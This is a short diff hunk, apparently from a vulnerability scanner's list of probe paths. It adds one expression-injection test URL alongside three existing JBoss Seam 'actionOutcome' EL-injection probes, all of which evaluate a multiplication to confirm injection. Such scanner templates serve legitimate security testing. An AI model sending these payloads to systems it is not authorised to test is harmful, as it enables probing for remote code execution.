@@ -28,3 +28,4 @@
 /admin-console/login.seam?actionOutcome=/success.xhtml%3F{{marker}}%3D%23%7B{{first}}*{{second}}%7D
 /admin-console/index.seam?actionOutcome=/success.xhtml%3F{{marker}}%3D%23%7B{{first}}*{{second}}%7D
 /seam-booking/home.seam?actionOutcome=/success.xhtml%3F{{marker}}%3D%23%7B{{first}}*{{second}}%7D
+/faces/pages/public/tableEditor/ajax/getClass().getName().concat(String.valueOf({{num1}}*{{num2}}))
